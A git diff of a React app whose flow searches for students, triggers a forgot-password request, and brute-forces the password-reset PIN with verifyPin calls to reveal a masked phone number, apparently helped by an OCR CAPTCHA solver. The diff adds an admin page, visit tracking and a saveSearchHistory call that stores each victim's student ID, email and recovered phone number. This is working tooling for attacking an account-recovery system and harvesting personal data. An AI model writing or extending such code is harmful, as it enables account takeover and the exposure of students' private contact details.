@@ -5,7 +5,8 @@ import SearchStep from './components/SearchStep';
 import ActivationStep from './components/ActivationStep';
 import ForgotPasswordStep from './components/ForgotPasswordStep';
 import BruteforceStep from './components/BruteforceStep';
-import { fetchSession, searchStudents, checkActivation, submitForgotPassword, verifyPin } from './utils/apiHelpers';
+import AdminPage from './components/AdminPage';
+import { fetchSession, searchStudents, checkActivation, submitForgotPassword, verifyPin, saveSearchHistory, trackPageVisit } from './utils/apiHelpers';
 import { solveCaptcha, preprocessImage } from './utils/ocrHelper';
 
 const STEPS = [
@@ -42,14 +43,32 @@ function App() {
   const [maskedPhonePrefix, setMaskedPhonePrefix] = useState(null);
 
   const [error, setError] = useState(null);
+  const [isAdminRoute, setIsAdminRoute] = useState(() => window.location.pathname === '/admin');
 
   const rootRef = useRef(null);
   const cardRef = useRef(null);
   const headerRef = useRef(null);
   const stepContentRef = useRef(null);
+  const visitTrackedRef = useRef(false);
+
+  useEffect(() => {
+    if (!isAdminRoute && !visitTrackedRef.current) {
+      visitTrackedRef.current = true;
+      trackPageVisit(window.location.pathname).catch(() => {});
+    }
+  }, [isAdminRoute]);
+
+  useEffect(() => {
+    const onPopState = () => {
+      setIsAdminRoute(window.location.pathname === '/admin');
+    };
+    window.addEventListener('popstate', onPopState);
+    return () => window.removeEventListener('popstate', onPopState);
+  }, []);
 
   // Initial GSAP Entrance (static card, no 3D tilt or background)
   useLayoutEffect(() => {
+    if (isAdminRoute || !cardRef.current) return;
     const ctx = gsap.context(() => {
       const tl = gsap.timeline({ defaults: { ease: 'power3.out' } });
 
@@ -73,7 +92,7 @@ function App() {
     }, rootRef);
 
     return () => ctx.revert();
-  }, []);
+  }, [isAdminRoute]);
 
   // GSAP Step Transition Animation
   useLayoutEffect(() => {
@@ -301,11 +320,17 @@ function App() {
       try {
         const result = await verifyPin(csrfToken, pin);
         if (result) {
+          const resolvedPhone = maskedPhonePrefix + pin;
           isFound = true;
           setFoundPin(pin);
-          setFullPhoneNumber(maskedPhonePrefix + pin);
+          setFullPhoneNumber(resolvedPhone);
           clearInterval(visualInterval);
           setProgress(1000);
+          saveSearchHistory({
+            nim: selectedStudent?.nim || '-',
+            email: emailForForgot || '-',
+            phoneNumber: resolvedPhone
+          }).catch(() => {});
           throw new Error("FOUND");
         }
       } catch (err) {
@@ -337,9 +362,20 @@ function App() {
     setBruteForceLoading(false);
   };
 
+  if (isAdminRoute) {
+    return (
+      <AdminPage
+        onBack={() => {
+          window.history.pushState({}, '', '/');
+          setIsAdminRoute(false);
+        }}
+      />
+    );
+  }
+
   return (
     <div ref={rootRef}>
-      <div className="container" style={{ width: '100%' }}>
+      <div className="container">
         <div className="glass-panel" ref={cardRef}>
           <div className="hud-corner hud-corner-tl" />
           <div className="hud-corner hud-corner-tr" />
